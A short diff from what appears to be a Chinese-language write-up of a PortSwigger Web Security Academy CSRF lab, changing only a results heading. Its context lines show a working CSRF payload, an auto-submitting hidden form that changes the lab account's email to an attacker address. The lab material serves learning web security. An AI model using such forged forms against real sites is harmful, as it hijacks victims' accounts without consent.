@@ -21,5 +21,5 @@ Payload = <form action="https://<靶场ID>.web-security-academy.net/my-account/c
     <input type="hidden" name="email" value="hacked_notoken_001@evil-user.net">
 </form>
 <script>document.forms[0].submit();</script>
-战果：
+## 🔍 4.战果：
 <img width="1917" height="518" alt="image" src="https://github.com/user-attachments/assets/5a9b50b0-da1e-4538-b148-d2702e45724f" />
